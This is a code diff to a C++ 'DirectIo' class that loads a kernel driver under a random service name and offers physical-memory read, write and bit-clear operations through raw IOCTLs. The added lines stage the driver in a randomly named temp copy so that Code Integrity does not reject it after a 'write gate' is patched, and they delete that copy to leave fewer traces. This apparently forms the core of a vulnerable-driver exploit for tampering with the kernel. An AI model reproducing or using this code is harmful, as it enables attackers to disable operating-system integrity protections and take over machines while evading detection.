@@ -40,16 +40,28 @@ bool DirectIo::Load(const std::wstring& image_path) {
 
     service_ = random_stem(8);
 
-    SC_HANDLE manager = OpenSCManagerW(nullptr, nullptr, SC_MANAGER_CREATE_SERVICE);
-    if (!manager) return false;
+    // Load from a throwaway copy. Patching the write gate dirties the image's
+    // cached pages, which makes CI reject the original path on the next load.
+    wchar_t temp[MAX_PATH] = {};
+    if (!GetTempPathW(MAX_PATH, temp)) return false;
+    module_name_ = random_stem(8) + L".sys";
+    std::wstring staged = std::wstring(temp) + module_name_;
+    if (!CopyFileW(image_path.c_str(), staged.c_str(), FALSE)) return false;
 
-    std::wstring nt_path = L"\\??\\" + image_path;
+    SC_HANDLE manager = OpenSCManagerW(nullptr, nullptr, SC_MANAGER_CREATE_SERVICE);
+    if (!manager) {
+        DeleteFileW(staged.c_str());
+        return false;
+    }
+
+    std::wstring nt_path = L"\\??\\" + staged;
     SC_HANDLE service = CreateServiceW(
         manager, service_.c_str(), service_.c_str(), SERVICE_START | SERVICE_STOP | DELETE,
         SERVICE_KERNEL_DRIVER, SERVICE_DEMAND_START, SERVICE_ERROR_IGNORE, nt_path.c_str(),
         nullptr, nullptr, nullptr, nullptr, nullptr);
     if (!service) {
         CloseServiceHandle(manager);
+        DeleteFileW(staged.c_str());
         return false;
     }
 
@@ -57,6 +69,7 @@ bool DirectIo::Load(const std::wstring& image_path) {
                    GetLastError() == ERROR_SERVICE_ALREADY_RUNNING;
     CloseServiceHandle(service);
     CloseServiceHandle(manager);
+    DeleteFileW(staged.c_str());
     if (!started) return false;
 
     std::wstring path = L"\\\\.\\" + service_;
@@ -121,6 +134,19 @@ bool DirectIo::Unmap(Request& request) {
                            sizeof(response), &returned, nullptr) != FALSE;
 }
 
+bool DirectIo::BitClear(uint64_t physical_address, uint8_t bit) {
+    if (device_ == INVALID_HANDLE_VALUE) return false;
+    #pragma pack(push, 1)
+    struct Payload {
+        uint64_t physical;
+        uint8_t bit;
+    } request = {physical_address, bit};
+    #pragma pack(pop)
+    DWORD returned = 0;
+    return DeviceIoControl(device_, 0x8011E0A0, &request, sizeof(request), nullptr, 0, &returned,
+                           nullptr) != FALSE;
+}
+
 bool DirectIo::Read(uint64_t physical_address, void* dst, uint32_t length) {
     uint8_t* out = static_cast<uint8_t*>(dst);
     while (length) {
@@ -156,6 +182,9 @@ bool DirectIo::Write(uint64_t physical_address, const void* src, uint32_t length
 }
 
 } // namespace tb
+
+
+
 
 
 
